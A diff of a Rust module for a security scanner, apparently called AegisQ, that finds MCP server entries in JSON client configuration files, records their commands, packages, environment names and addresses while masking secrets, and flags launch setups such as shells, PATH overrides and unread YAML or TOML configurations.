@@ -2,12 +2,21 @@
 //! experimental, behind `aegisq scan --ai`, UNREVIEWED.
 //!
 //! A file is read when its name is a known MCP client configuration
-//! ([`KNOWN_FILES`]), or when it is a `.json` file whose text names an
-//! `mcpServers` or `servers` key and whose members have a `command` or
-//! an address (by shape). JSON with comments, trailing commas (VS Code's
+//! (`KNOWN_FILES`), or when it is a JSON file (`.json`, `.jsonc`,
+//! `.code-workspace`) that names servers. Servers are the members of an
+//! object under one of `CERTAIN_KEYS` at any depth (`devcontainer.json`,
+//! a workspace file), under a `servers` or `mcp` key when they have a
+//! `command` or an address (by shape), and of a known file as a whole when
+//! it has no such key. JSON with comments, trailing commas (VS Code's
 //! `mcp.json`) or a byte order mark is accepted, and a key given twice is
-//! read twice. YAML and TOML are not read: a file of those formats that
-//! names MCP servers is a coverage failure.
+//! read twice.
+//!
+//! **What names servers and is not read is counted.** Servers given as a
+//! list, a string or an entry without a command or an address, a known file
+//! that names none, and YAML and TOML with such a key each give a warning,
+//! and the file is a coverage failure. One limit is kept on purpose: in
+//! Claude Code's own `.claude.json`, only the top-level and per-project
+//! `mcpServers` are looked at, since the rest is the user's history.
 //!
 //! **Bounded.** Files over [`MAX_FILE`] bytes or nested deeper than
 //! [`MAX_DEPTH`] are skipped with a warning; at most [`MAX_SERVERS`]
@@ -24,7 +33,7 @@
 //! | Field | Kept | Never kept |
 //! |---|---|---|
 //! | server name (the key) | control and other invisible characters dropped, secrets masked, at most 64 characters | a name that holds a URL |
-//! | `command` | the base name (`npx`, a path's last segment) when it is a plain program name (`[A-Za-z0-9._+-]`, at most 64) | the rest of the path; a command with embedded arguments or spaces entirely |
+//! | `command` | the base name (`npx`, a path's last segment; the first word of a list, where the client takes one) when it is a plain program name (`[A-Za-z0-9._+-]`, at most 64) | the rest of the path; a command with embedded arguments or spaces entirely |
 //! | `args` | for `npx`, `uvx` and `docker run` (`podman run`) only: each package or image, when it is a plain name of a registry, every flag before it is known to the launcher's flag table, and it matches no credential pattern; and whether it is pinned to one exact version | every other argument; a path, URL, repository or alias in a package's place; the package after an unknown flag |
 //! | `env` | variable names, when well formed and unlike a credential | every value |
 //! | `url`, `serverUrl`, `httpUrl` | each normalised: scheme, host, port ([`super::endpoint::normalise`]) | userinfo, path, query, fragment |
@@ -34,8 +43,10 @@
 //! packages (`npx -p a -p b`, `uvx --with b a`) or names more addresses gives
 //! one asset for each, so that a policy sees them all. A package whose
 //! registry is not certain (the launcher is given by its path, another
-//! package index is set) keeps its name, without ecosystem, package URL or
-//! pin.
+//! package index is set, `env` sets `PATH` or code to load) keeps its
+//! name, without ecosystem, package URL or pin. A launcher that runs a
+//! command of its own (`npx -c`, a shell, an interpreter or a path) gives an
+//! asset without a package; what it installs is listed beside it.
 //!
 //! An `env` or `headers` value is read in memory only to classify it
 //! ([`super::credentials::classify`]): a literal under a credential-like
@@ -98,6 +109,15 @@ pub const NOTE_PACKAGE_OTHER: &str =
 pub const NOTE_OTHER_INDEX: &str =
     "a package index or package manager configuration is set, so the package may not be the default registry's of that name";
 pub const NOTE_LAUNCHER_PATH: &str = "the launcher is given by its path, so it may not be the program of that name";
+pub const NOTE_CALL: &str =
+    "the arguments run a command of their own (npx --call, a shell, an interpreter or a path), so no package says what runs";
+pub const NOTE_CALL_PACKAGE: &str = "the package is installed for a command that need not come from it";
+pub const NOTE_COMMAND_NAME: &str = "the command that runs is not named like the package, so it may come from somewhere else";
+pub const NOTE_PATH_SET: &str = "PATH or code to load is set in env, so the launcher may be another program or run other code";
+pub const NOTE_CWD: &str =
+    "a working directory is set: a package manager configuration or a package there can take the place of the registry's";
+pub const NOTE_ENV_FILE: &str = "envFile names a file of further variables, which is not read with this server";
+pub const NOTE_NOT_UNDERSTOOD: &str = "the entry has no command or address that AegisQ reads, so what it starts is not known";
 pub const NOTE_MORE_PACKAGES: &str = "the command installs more than one package; each is listed";
 pub const NOTE_MORE_URLS: &str = "the server has more than one url; each is listed";
 pub const NOTE_NAME_DROPPED: &str = "the server's name holds a URL or a credential, or is too long, and is not recorded in full";
@@ -118,6 +138,13 @@ pub const NOTES: &[&str] = &[
     NOTE_PACKAGE_OTHER,
     NOTE_OTHER_INDEX,
     NOTE_LAUNCHER_PATH,
+    NOTE_CALL,
+    NOTE_CALL_PACKAGE,
+    NOTE_COMMAND_NAME,
+    NOTE_PATH_SET,
+    NOTE_CWD,
+    NOTE_ENV_FILE,
+    NOTE_NOT_UNDERSTOOD,
     NOTE_MORE_PACKAGES,
     NOTE_MORE_URLS,
     NOTE_NAME_DROPPED,
@@ -135,42 +162,59 @@ const SETTINGS_DIRS: &[&str] = &[".gemini", ".vscode", "user"];
 /// Claude Code's own file, which also lists servers per project.
 const CLAUDE_CODE_FILE: &str = ".claude.json";
 
+/// Known files that hold more than servers: no server in one says nothing.
+const MIXED_FILES: &[&str] = &["claude_desktop_config.json"];
+
 /// Why a file is read.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 enum Kind {
     /// By its name (and, for a file that holds much else, a servers key).
     Known,
-    /// It names an `mcpServers` key.
+    /// It names one of [`CERTAIN_KEYS`].
     Named,
-    /// It names only a `servers` key: MCP servers or something else, which
-    /// the members' shape decides.
+    /// It names only a `servers` or `mcp` key: MCP servers or something
+    /// else, which the place and the members' shape decide.
     Shape,
 }
 
+/// Keys that name MCP servers wherever they are: most clients', Python and
+/// Codex spellings, Zed's, and VS Code's in one dotted key.
+const CERTAIN_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers"];
+/// The keys whose place the index of a file keeps.
+const SITE_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers", "servers", "mcp", "projects", "properties"];
+/// Members beside servers that name none.
+const OTHER_MEMBERS: &[&str] = &["$schema", "inputs", "version", "name", "description", "projects", "properties"];
+
 /// A JSON string that may spell one of the server keys, with or without
 /// `\u` escapes.
-static SERVER_KEY_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r#""(?:[A-Za-z]|\\u00[0-9A-Fa-f]{2}){7}(?:(?:[A-Za-z]|\\u00[0-9A-Fa-f]{2}){3})?""#).expect("key regex"));
-/// A `servers` key whose value is an object (an OpenAPI document's is a list).
-static SERVERS_OBJECT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""servers"\s*:\s*\{"#).expect("object regex"));
-/// `mcpServers:` in YAML, `[mcp_servers.x]` in TOML.
-static OTHER_FORMAT_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r#"(?m)^[ \t\[-]*["']?(?:mcpServers|mcp_servers)["']?[ \t]*[:=.\]]"#).expect("other format regex"));
+static SERVER_KEY_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""(?:[A-Za-z_.]|\\u00[0-9A-Fa-f]{2}){3,15}""#).expect("key regex"));
+/// A `servers` or `mcp` key whose value is an object (an OpenAPI document's
+/// `servers` is a list).
+static SERVERS_OBJECT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""(?:servers|mcp)"\s*:\s*\{"#).expect("object regex"));
+static MCP_OBJECT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""mcp"\s*:\s*\{"#).expect("object regex"));
+/// The name as a key: `mcpServers:` in YAML, also in flow style, and the
+/// part of a TOML table (`[mcp_servers.x]`, `[profiles.dev.mcp_servers.x]`).
+/// A longer word is another key (`approved_mcp_servers` of a policy).
+static OTHER_FORMAT_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?:^|[^A-Za-z0-9_])(?:mcpServers|mcp_servers)["']?[ \t]*(?:[:=.\]]|\r?$)"#).expect("other format regex")
+});
 
-/// Whether `text` names an `mcpServers` and a `servers` key, as a client
-/// would read them: an escaped spelling (`"mcp\u0053ervers"`) is the same key.
+/// Whether `text` names one of [`CERTAIN_KEYS`], and whether it names a
+/// `servers` or an `mcp` object, as a client would read them: an escaped
+/// spelling (`"mcp\u0053ervers"`) is the same key.
 fn server_keys(text: &str) -> (bool, bool) {
-    let (mut mcp, mut plain) = (text.contains("\"mcpServers\""), text.contains("\"servers\""));
-    if !(mcp && plain) && text.contains("\\u00") {
+    let mut certain = CERTAIN_KEYS.iter().any(|k| text.contains(&format!("\"{k}\"")));
+    let mut plain = text.contains("\"servers\"") || MCP_OBJECT_RE.is_match(text);
+    if !(certain && plain) && text.contains("\\u00") {
         for m in SERVER_KEY_RE.find_iter(text).filter(|m| m.as_str().contains('\\')) {
             match serde_json::from_str::<String>(m.as_str()).as_deref() {
-                Ok("mcpServers") => mcp = true,
-                Ok("servers") => plain = true,
+                Ok(k) if CERTAIN_KEYS.contains(&k) => certain = true,
+                Ok("servers" | "mcp") => plain = true,
                 _ => {}
             }
         }
     }
-    (mcp, plain)
+    (certain, plain)
 }
 
 fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
@@ -178,7 +222,7 @@ fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
     if KNOWN_FILES.contains(&n.as_str()) {
         return Some(Kind::Known);
     }
-    if !n.ends_with(".json") && !n.ends_with(".jsonc") {
+    if ![".json", ".jsonc", ".code-workspace"].iter().any(|e| n.ends_with(e)) {
         return None;
     }
     let parent = rel_path.rsplit('/').nth(1).unwrap_or_default().to_ascii_lowercase();
@@ -193,12 +237,32 @@ fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
 }
 
 /// Whether a configuration file that is not JSON names MCP servers
-/// (Codex's `config.toml`, a YAML file), and whether it does so as a key.
-/// This module does not read those formats, so the caller reports the gap,
-/// and takes no bare value from the file: its `env` holds secrets too.
+/// (Codex's `config.toml`, a YAML file), and whether it does so as a key,
+/// at any place of a line that is no comment. This module does not read
+/// those formats, so the caller reports the gap, and takes no bare value
+/// from the file: its `env` holds secrets too.
 pub(crate) fn named_in_other_format(text: &str) -> (bool, bool) {
-    let named = text.contains("mcpServers") || text.contains("mcp_servers");
-    (named, named && OTHER_FORMAT_RE.is_match(text))
+    let escaped = text.contains("\\u00") && server_keys(text).0;
+    let named = escaped || text.contains("mcpServers") || text.contains("mcp_servers");
+    let as_key = || text.lines().any(|line| OTHER_FORMAT_RE.find(line).is_some_and(|m| m.start() < comment_start(line)));
+    (named, named && (escaped || as_key()))
+}
+
+/// Where the comment of a YAML or TOML line starts, or its length: at a `#`
+/// that starts the line or follows a space, outside quotes. A quote that is
+/// not closed keeps what follows out of a comment, so that it counts.
+fn comment_start(line: &str) -> usize {
+    let (mut quote, mut before) = (None, b' ');
+    for (i, b) in line.bytes().enumerate() {
+        match (quote, b) {
+            (None, b'"' | b'\'') => quote = Some(b),
+            (Some(q), _) if q == b => quote = None,
+            (None, b'#') if before.is_ascii_whitespace() => return i,
+            _ => {}
+        }
+        before = b;
+    }
+    line.len()
 }
 
 /// Blank out a byte order mark, `//` and `/* */` comments and trailing
@@ -223,9 +287,16 @@ pub fn strip_jsonc(text: &str) -> (String, usize) {
                 }
             }
             b'/' if b.get(i + 1) == Some(&b'/') => {
-                while i < b.len() && b[i] != b'\n' {
-                    out[i] = b' ';
-                    i += 1;
+                // At every line end of JSON's readers: a lone carriage
+                // return ends the comment for them, and what follows counts.
+                while i < b.len() && !matches!(b[i], b'\n' | b'\r') {
+                    let separator = b[i..].starts_with("\u{2028}".as_bytes()) || b[i..].starts_with("\u{2029}".as_bytes());
+                    let n = if separator { 3 } else { 1 };
+                    out[i..i + n].fill(b' ');
+                    i += n;
+                    if separator {
+                        break;
+                    }
                 }
                 continue;
             }
@@ -356,6 +427,30 @@ struct Args {
     truncated: bool,
 }
 
+impl Args {
+    fn push(&mut self, s: String) {
+        if self.items.len() < MAX_ARGS {
+            self.items.push(s);
+        } else {
+            self.truncated = true;
+        }
+    }
+    fn append(&mut self, other: Args) {
+        self.truncated |= other.truncated;
+        other.items.into_iter().for_each(|s| self.push(s));
+    }
+    /// The arguments left in a list.
+    fn rest_of<'de, A: SeqAccess<'de>>(mut seq: A) -> Result<Args, A::Error> {
+        let mut a = Args::default();
+        while let Some(s) = seq.next_element::<Str>()? {
+            // An argument that was not read stays in its place, as text no
+            // launcher rule takes for a package.
+            a.push(s.text().unwrap_or_default().to_string());
+        }
+        Ok(a)
+    }
+}
+
 impl<'de> Deserialize<'de> for Args {
     fn deserialize<D: Deserializer<'de>>(d: D) -> Result<Self, D::Error> {
         struct V;
@@ -364,18 +459,8 @@ impl<'de> Deserialize<'de> for Args {
             fn expecting(&self, f: &mut fmt::Formatter) -> fmt::Result {
                 f.write_str("a list of arguments")
             }
-            fn visit_seq<A: SeqAccess<'de>>(self, mut seq: A) -> Result<Args, A::Error> {
-                let mut a = Args::default();
-                while let Some(s) = seq.next_element::<Str>()? {
-                    if a.items.len() < MAX_ARGS {
-                        // An argument that was not read stays in its place,
-                        // as text no launcher rule takes for a package.
-                        a.items.push(s.text().unwrap_or_default().to_string());
-                    } else {
-                        a.truncated = true;
-                    }
-                }
-                Ok(a)
+            fn visit_seq<A: SeqAccess<'de>>(self, seq: A) -> Result<Args, A::Error> {
+                Args::rest_of(seq)
             }
             otherwise!(Args, Args { truncated: true, ..Args::default() }; scalar str map);
             otherwise!(Args, Args::default(); null);
@@ -480,18 +565,89 @@ impl<'de> Deserialize<'de> for Names {
     }
 }
 
+/// `command`: a program's name; the program and its arguments in one list
+/// (opencode); or an object with `path`, `args` and `env` (Zed). The last two
+/// are taken only from those clients' keys.
+#[derive(Default)]
+struct Command {
+    /// It is a list or an object.
+    nested: bool,
+    program: Str,
+    args: Args,
+    env: Names,
+}
+
+impl<'de> Deserialize<'de> for Command {
+    fn deserialize<D: Deserializer<'de>>(d: D) -> Result<Self, D::Error> {
+        struct V;
+        impl<'de> Visitor<'de> for V {
+            type Value = Command;
+            fn expecting(&self, f: &mut fmt::Formatter) -> fmt::Result {
+                f.write_str("a command")
+            }
+            fn visit_str<E>(self, s: &str) -> Result<Command, E> {
+                let program = if s.len() <= MAX_STRING { Str::Text(s.to_string()) } else { Str::Unread };
+                Ok(Command { program, ..Command::default() })
+            }
+            fn visit_seq<A: SeqAccess<'de>>(self, mut seq: A) -> Result<Command, A::Error> {
+                let program = match seq.next_element::<Str>()? {
+                    Some(Str::Text(s)) => Str::Text(s),
+                    _ => Str::Unread,
+                };
+                Ok(Command { nested: true, program, args: Args::rest_of(seq)?, ..Command::default() })
+            }
+            fn visit_map<A: MapAccess<'de>>(self, mut map: A) -> Result<Command, A::Error> {
+                let mut c = Command { nested: true, ..Command::default() };
+                while let Some(key) = map.next_key::<Str>()? {
+                    match key.text() {
+                        Some("path") => c.program = map.next_value()?,
+                        Some("args") => c.args = map.next_value()?,
+                        Some("env") => c.env.merge(map.next_value()?),
+                        _ => {
+                            map.next_value::<IgnoredAny>()?;
+                        }
+                    }
+                }
+                if !c.program.present() {
+                    c.program = Str::Unread;
+                }
+                Ok(c)
+            }
+            otherwise!(Command, Command { program: Str::Unread, ..Command::default() }; scalar);
+            otherwise!(Command, Command::default(); null);
+        }
+        d.deserialize_any(V)
+    }
+}
+
+/// What stands where an object is expected.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+enum Form {
+    /// Nothing: `null`, `false`, an empty text, list or object.
+    #[default]
+    Empty,
+    Object,
+    /// Something that is not read.
+    Other,
+}
+
 /// One server: the allow-listed fields only.
 #[derive(Default)]
 struct Server {
-    is_object: bool,
+    form: Form,
     transport: Str,
     command: Str,
+    /// Whether `command` is a list or an object.
+    nested_command: bool,
     args: Args,
     env: Names,
     url: Str,
     server_url: Str,
     http_url: Str,
     headers: Names,
+    /// Whether `cwd` and `envFile` are set.
+    cwd: Str,
+    env_file: Str,
 }
 
 impl Server {
@@ -511,13 +667,24 @@ impl<'de> Deserialize<'de> for Server {
                 f.write_str("an MCP server object")
             }
             fn visit_map<A: MapAccess<'de>>(self, mut map: A) -> Result<Server, A::Error> {
-                let mut s = Server { is_object: true, ..Server::default() };
+                let mut s = Server::default();
+                // The arguments of a command that is not a text.
+                let mut own_args = Args::default();
                 while let Some(key) = map.next_key::<Str>()? {
+                    s.form = Form::Object;
                     match key.text() {
                         Some("type" | "transport") => s.transport = map.next_value()?,
-                        Some("command") => s.command = map.next_value()?,
+                        Some("command") => {
+                            let c: Command = map.next_value()?;
+                            s.command = c.program;
+                            s.nested_command = c.nested;
+                            own_args = c.args;
+                            s.env.merge(c.env);
+                        }
                         Some("args") => s.args = map.next_value()?,
-                        Some("env") => s.env.merge(map.next_value()?),
+                        Some("env" | "environment") => s.env.merge(map.next_value()?),
+                        Some("cwd") => s.cwd = map.next_value()?,
+                        Some("envFile") => s.env_file = map.next_value()?,
                         Some("url") => s.url = map.next_value()?,
                         Some("serverUrl") => s.server_url = map.next_value()?,
                         Some("httpUrl") => s.http_url = map.next_value()?,
@@ -527,9 +694,33 @@ impl<'de> Deserialize<'de> for Server {
                         }
                     }
                 }
+                own_args.append(std::mem::take(&mut s.args));
+                s.args = own_args;
                 Ok(s)
             }
-            otherwise!(Server, Server::default(); scalar null str seq);
+            fn visit_bool<E>(self, b: bool) -> Result<Server, E> {
+                Ok(Server { form: if b { Form::Other } else { Form::Empty }, ..Server::default() })
+            }
+            fn visit_i64<E>(self, _: i64) -> Result<Server, E> {
+                Ok(Server { form: Form::Other, ..Server::default() })
+            }
+            fn visit_u64<E>(self, _: u64) -> Result<Server, E> {
+                Ok(Server { form: Form::Other, ..Server::default() })
+            }
+            fn visit_f64<E>(self, _: f64) -> Result<Server, E> {
+                Ok(Server { form: Form::Other, ..Server::default() })
+            }
+            fn visit_str<E>(self, s: &str) -> Result<Server, E> {
+                Ok(Server { form: if s.is_empty() { Form::Empty } else { Form::Other }, ..Server::default() })
+            }
+            fn visit_seq<A: SeqAccess<'de>>(self, mut seq: A) -> Result<Server, A::Error> {
+                let mut form = Form::Empty;
+                while seq.next_element::<IgnoredAny>()?.is_some() {
+                    form = Form::Other;
+                }
+                Ok(Server { form, ..Server::default() })
+            }
+            otherwise!(Server, Server::default(); null);
         }
         d.deserialize_any(V)
     }
@@ -541,6 +732,9 @@ impl<'de> Deserialize<'de> for Server {
 struct Servers {
     items: Vec<(Option<String>, Server)>,
     truncated: bool,
+    form: Form,
+    /// In a list: whether a member has a `command`.
+    commands: bool,
 }
 
 impl<'de> Deserialize<'de> for Servers {
@@ -554,6 +748,7 @@ impl<'de> Deserialize<'de> for Servers {
             fn visit_map<A: MapAccess<'de>>(self, mut map: A) -> Result<Servers, A::Error> {
                 let mut s = Servers::default();
                 while let Some(name) = map.next_key::<Str>()? {
+                    s.form = Form::Object;
                     if s.items.len() >= MAX_SERVERS {
                         s.truncated = true;
                         map.next_value::<IgnoredAny>()?;
@@ -563,160 +758,110 @@ impl<'de> Deserialize<'de> for Servers {
                 }
                 Ok(s)
             }
-            otherwise!(Servers, Servers::default(); scalar null str seq);
-        }
-        d.deserialize_any(V)
-    }
-}
-
-/// The server groups directly inside one object, each with its key
-/// (`mcpServers` or `servers`), in file order; every other field is skipped
-/// unread. A key given twice gives two groups: clients take the last, and a
-/// file cannot hide a server by a second key.
-#[derive(Default)]
-struct Section(Vec<(&'static str, Servers)>);
-
-impl<'de> Deserialize<'de> for Section {
-    fn deserialize<D: Deserializer<'de>>(d: D) -> Result<Self, D::Error> {
-        struct V;
-        impl<'de> Visitor<'de> for V {
-            type Value = Section;
-            fn expecting(&self, f: &mut fmt::Formatter) -> fmt::Result {
-                f.write_str("an object with MCP servers")
-            }
-            fn visit_map<A: MapAccess<'de>>(self, mut map: A) -> Result<Section, A::Error> {
-                let mut s = Section::default();
-                while let Some(key) = map.next_key::<Str>()? {
-                    match key.text() {
-                        Some("mcpServers") => s.0.push(("mcpServers", map.next_value()?)),
-                        Some("servers") => s.0.push(("servers", map.next_value()?)),
-                        _ => {
-                            map.next_value::<IgnoredAny>()?;
-                        }
-                    }
+            fn visit_seq<A: SeqAccess<'de>>(self, mut seq: A) -> Result<Servers, A::Error> {
+                let mut s = Servers::default();
+                while let Some(member) = seq.next_element::<Server>()? {
+                    s.form = Form::Other;
+                    s.commands |= member.command.present();
                 }
                 Ok(s)
             }
-            otherwise!(Section, Section::default(); scalar null str seq);
+            fn visit_bool<E>(self, b: bool) -> Result<Servers, E> {
+                Ok(Servers { form: if b { Form::Other } else { Form::Empty }, ..Servers::default() })
+            }
+            fn visit_str<E>(self, s: &str) -> Result<Servers, E> {
+                Ok(Servers { form: if s.is_empty() { Form::Empty } else { Form::Other }, ..Servers::default() })
+            }
+            fn visit_i64<E>(self, _: i64) -> Result<Servers, E> {
+                Ok(Servers { form: Form::Other, ..Servers::default() })
+            }
+            fn visit_u64<E>(self, _: u64) -> Result<Servers, E> {
+                Ok(Servers { form: Form::Other, ..Servers::default() })
+            }
+            fn visit_f64<E>(self, _: f64) -> Result<Servers, E> {
+                Ok(Servers { form: Form::Other, ..Servers::default() })
+            }
+            otherwise!(Servers, Servers::default(); null);
         }
         d.deserialize_any(V)
     }
 }
 
-/// `projects` of Claude Code's `~/.claude.json`, one [`Section`] per
-/// project in file order. The keys are the projects' absolute paths, which
-/// name the user: they are skipped unread ([`IgnoredAny`]), never kept.
-#[derive(Default)]
-struct Projects(Vec<Section>);
-
-impl<'de> Deserialize<'de> for Projects {
-    fn deserialize<D: Deserializer<'de>>(d: D) -> Result<Self, D::Error> {
-        struct V;
-        impl<'de> Visitor<'de> for V {
-            type Value = Projects;
-            fn expecting(&self, f: &mut fmt::Formatter) -> fmt::Result {
-                f.write_str("a map of projects")
-            }
-            fn visit_map<A: MapAccess<'de>>(self, mut map: A) -> Result<Projects, A::Error> {
-                let mut p = Projects::default();
-                while map.next_key::<IgnoredAny>()?.is_some() {
-                    p.0.push(map.next_value()?);
-                }
-                Ok(p)
-            }
-            otherwise!(Projects, Projects::default(); scalar null str seq);
-        }
-        d.deserialize_any(V)
-    }
-}
-
-/// The top level: `mcpServers` and `servers`, the same inside `mcp` (VS Code
-/// user settings), and `projects` (Claude Code), each as often as given;
-/// everything else is skipped unread. Nothing in it makes another part
-/// unreadable, whatever its type.
-#[derive(Default)]
-struct Root {
-    is_object: bool,
-    own: Section,
-    mcp: Vec<Section>,
-    projects: Vec<Projects>,
-}
-
-impl<'de> Deserialize<'de> for Root {
-    fn deserialize<D: Deserializer<'de>>(d: D) -> Result<Self, D::Error> {
-        struct V;
-        impl<'de> Visitor<'de> for V {
-            type Value = Root;
-            fn expecting(&self, f: &mut fmt::Formatter) -> fmt::Result {
-                f.write_str("an MCP client configuration")
-            }
-            fn visit_map<A: MapAccess<'de>>(self, mut map: A) -> Result<Root, A::Error> {
-                let mut r = Root { is_object: true, ..Root::default() };
-                while let Some(key) = map.next_key::<Str>()? {
-                    match key.text() {
-                        Some("mcpServers") => r.own.0.push(("mcpServers", map.next_value()?)),
-                        Some("servers") => r.own.0.push(("servers", map.next_value()?)),
-                        Some("mcp") => r.mcp.push(map.next_value()?),
-                        Some("projects") => r.projects.push(map.next_value()?),
-                        _ => {
-                            map.next_value::<IgnoredAny>()?;
-                        }
-                    }
-                }
-                Ok(r)
-            }
-            otherwise!(Root, Root::default(); scalar null str seq);
-        }
-        d.deserialize_any(V)
-    }
-}
-
-/// A servers object with the place of its key.
-struct Group {
+/// Where one of [`SITE_KEYS`] is.
+struct Site {
+    key: &'static str,
     /// The nesting of the key: 1 at the top level.
     depth: usize,
-    /// Where the key starts.
+    /// Where the key starts, and where its value starts and ends.
     at: usize,
-    servers: Servers,
+    value: usize,
+    end: usize,
+    /// The site key whose value this one is directly in, or `""`, and the
+    /// top-level one it is anywhere in.
+    parent: &'static str,
+    top: &'static str,
 }
 
-/// The groups of a file: for Claude Code's `~/.claude.json` the top-level
-/// `mcpServers`, then each project's; else `mcpServers` and `servers` at the
-/// top level, then those inside `mcp`.
-fn groups(root: Root, index: &Index, claude_code: bool) -> Vec<Group> {
-    let mut out = Vec::new();
-    let outer: Vec<(&str, Vec<Section>)> = if claude_code {
-        root.projects.into_iter().map(|p| ("projects", p.0)).collect()
-    } else {
-        root.mcp.into_iter().map(|s| ("mcp", vec![s])).collect()
-    };
-    place(&mut out, index, vec![root.own], claude_code, 1, 0);
-    // The n-th value of a key belongs to the n-th place of the key.
-    let mut from = 0;
-    for (key, sections) in outer {
-        let at = index.find(1, key, from).unwrap_or(from);
-        from = at + 1;
-        place(&mut out, index, sections, claude_code, if claude_code { 3 } else { 2 }, at);
-    }
-    out
+/// How far a group's key says that its members are MCP servers.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Claim {
+    /// It names MCP servers: a member that is not read is a gap.
+    Certain,
+    /// It may name something else: the members' shape decides.
+    Shape,
+    /// The whole of a file with a known name: servers without a key.
+    Flat,
 }
 
-/// Add the groups of `sections`, whose keys are at `depth` after `base`.
-fn place(out: &mut Vec<Group>, index: &Index, sections: Vec<Section>, claude_code: bool, depth: usize, base: usize) {
-    let mut all: Vec<(&str, Servers)> = sections.into_iter().flat_map(|s| s.0).collect();
-    all.sort_by_key(|(k, _)| *k != "mcpServers");
-    if claude_code {
-        all.retain(|(k, _)| *k == "mcpServers");
-    }
-    let (mut from, mut last) = (base, "");
-    for (key, servers) in all {
-        if key != last {
-            (from, last) = (base, key);
+/// An object of servers, and the place of its key.
+struct Group {
+    key: &'static str,
+    depth: usize,
+    at: usize,
+    value: usize,
+    end: usize,
+    claim: Claim,
+}
+
+/// The groups of a file. For Claude Code's `~/.claude.json` they are the
+/// top-level `mcpServers`, then each project's. Else every key of
+/// [`CERTAIN_KEYS`], `servers` at the top level or inside `mcp`, and `mcp`
+/// itself at the top level (opencode); with `flat`, also the top level.
+/// A key inside a group is a server's own text, and no group.
+fn groups(index: &Index, kind: Kind, claude_code: bool, flat: bool) -> Vec<Group> {
+    let mut out: Vec<(usize, Group)> = Vec::new();
+    let mut inside = 0;
+    for s in index.sites.iter() {
+        let certain_key = CERTAIN_KEYS.contains(&s.key);
+        let claim = if claude_code {
+            let place = s.depth == 1 || (s.depth == 3 && s.top == "projects");
+            (s.key == "mcpServers" && place).then_some(Claim::Certain)
+        } else if certain_key || (s.key == "servers" && (s.parent == "mcp" || (s.depth == 1 && kind == Kind::Known))) {
+            // Under `properties` stands the description of the key (JSON
+            // Schema), not a list of servers.
+            Some(if s.parent == "properties" { Claim::Shape } else { Claim::Certain })
+        } else {
+            (s.depth == 1 && matches!(s.key, "servers" | "mcp")).then_some(Claim::Shape)
+        };
+        let Some(claim) = claim.filter(|_| s.at >= inside) else { continue };
+        if claim == Claim::Certain {
+            inside = s.end;
         }
-        let at = index.find(depth, key, from).unwrap_or(from);
-        from = at + 1;
-        out.push(Group { depth, at, servers });
+        // The usual places first, in the order clients document them.
+        let order = match (s.key, s.depth, s.parent) {
+            ("mcpServers", 1, _) => 0,
+            ("servers", 1, _) => 1,
+            ("mcpServers", _, "mcp") => 2,
+            ("servers", _, "mcp") => 3,
+            _ => 4,
+        };
+        out.push((order, Group { key: s.key, depth: s.depth, at: s.at, value: s.value, end: s.end, claim }));
     }
+    if flat {
+        out.push((5, Group { key: "", depth: 0, at: 0, value: 0, end: index.len, claim: Claim::Flat }));
+    }
+    out.sort_by_key(|(order, _)| *order);
+    out.into_iter().map(|(_, g)| g).collect()
 }
 
 /// Where every object key of a file is, by nesting and decoded name, and
@@ -725,6 +870,8 @@ fn place(out: &mut Vec<Group>, index: &Index, sections: Vec<Section>, claude_cod
 /// start of the file).
 struct Index<'a> {
     keys: HashMap<(usize, Cow<'a, str>), Vec<usize>>,
+    sites: Vec<Site>,
+    len: usize,
     lines: credentials::Lines,
 }
 
@@ -733,11 +880,21 @@ impl<'a> Index<'a> {
     fn new(clean: &'a str) -> Self {
         let b = clean.as_bytes();
         let mut keys: HashMap<(usize, Cow<'a, str>), Vec<usize>> = HashMap::new();
-        let (mut i, mut depth) = (0usize, 0usize);
+        let mut sites: Vec<Site> = Vec::new();
+        // For every object or list that is open, the key it is the value of
+        // and that key's site.
+        let mut open: Vec<(&'static str, Option<usize>)> = Vec::new();
+        let mut last: (&'static str, Option<usize>) = ("", None);
+        let mut i = 0usize;
         while i < b.len() {
             match b[i] {
-                b'{' | b'[' => depth += 1,
-                b'}' | b']' => depth = depth.saturating_sub(1),
+                b'{' | b'[' => open.push(std::mem::take(&mut last)),
+                b'}' | b']' => {
+                    if let Some((_, Some(site))) = open.pop() {
+                        sites[site].end = i + 1;
+                    }
+                }
+                b',' => last = ("", None),
                 b'"' => {
                     let start = i;
                     i += 1;
@@ -745,25 +902,45 @@ impl<'a> Index<'a> {
                         i += if b[i] == b'\\' { 2 } else { 1 };
                     }
                     let Some(key) = clean.get(start + 1..i.min(b.len())) else { break };
-                    if clean.get(i + 1..).is_some_and(|r| r.trim_start().starts_with(':')) {
+                    let after = clean.get(i + 1..).unwrap_or_default().trim_start();
+                    if after.starts_with(':') {
                         let key = match key.contains('\\') {
                             true => clean.get(start..=i).and_then(|k| serde_json::from_str(k).ok()).map_or(Cow::Borrowed(key), Cow::Owned),
                             false => Cow::Borrowed(key),
                         };
-                        keys.entry((depth, key)).or_default().push(start);
+                        last = ("", None);
+                        if let Some(site) = SITE_KEYS.iter().find(|k| **k == key) {
+                            last = (site, Some(sites.len()));
+                            let value = clean.len() - after.len() + 1;
+                            let parent = open.last().map_or("", |o| o.0);
+                            let top = open.get(1).map_or("", |o| o.0);
+                            sites.push(Site { key: site, depth: open.len(), at: start, value, end: value, parent, top });
+                        }
+                        keys.entry((open.len(), key)).or_default().push(start);
                     }
                 }
                 _ => {}
             }
             i += 1;
         }
-        Index { keys, lines: credentials::Lines::new(clean) }
+        Index { keys, sites, len: clean.len(), lines: credentials::Lines::new(clean) }
     }
 
     /// The first place of `key` at `depth` at or after byte `from`.
